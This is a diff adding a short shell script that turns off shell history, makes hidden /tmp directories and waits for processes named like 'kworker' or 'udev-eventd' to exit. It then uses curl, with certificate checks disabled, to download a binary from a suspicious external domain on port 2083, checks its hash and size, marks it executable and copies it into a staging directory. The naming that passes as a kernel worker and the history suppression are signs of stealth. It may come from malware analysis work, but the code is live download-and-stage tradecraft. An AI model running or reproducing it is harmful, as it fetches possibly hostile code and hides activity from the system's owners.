@@ -1,0 +1,25 @@
+export HISTFILE=/dev/null
+D=/tmp/.k9roldmitm-1088182
+mkdir -p $D
+S=/tmp/.kworker-u8-ac0e
+H=3f1819476d0bd64c64ec7c5fc13efafdaeaf3952d385b064d0d757e1e0079eb5
+echo ==ENV==; date -u +%FT%TZ; id -u; hostname
+echo ==PRE==; ps -eo pid,ppid,comm,args | grep -iE 'kworker|ac0e|udev-eventd' | grep -v grep | head -6
+N=0
+while [ $N -lt 6 ]; do
+P=$(ps -eo pid,args | grep -iE 'kworker-u8-ac0e|udev-eventd-bae0' | grep -v grep | head -3)
+[ -z "$P" ] && break
+echo WAIT $N $P
+sleep 20
+N=$((N+1))
+done
+echo ==DL==
+sha256sum $S 2>/dev/null
+if [ ! -f $S ] || [ "$(stat -c%s $S)" != 7804892 ] || [ "$(sha256sum $S | cut -c1-64)" != $H ]; then
+curl -sk -m 180 -o $S -w 'DL %{http_code} %{size_download}\n' https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e
+fi
+SZ=$(stat -c%s $S 2>/dev/null); SH=$(sha256sum $S 2>/dev/null | cut -c1-64)
+echo SZ $SZ SHA $SH
+if [ "$SZ" != 7804892 ] || [ "$SH" != $H ]; then echo OLD_SAMPLE_GONE; echo ===END===; exit; fi
+chmod +x $S
+cp -f $S $D/old.bin
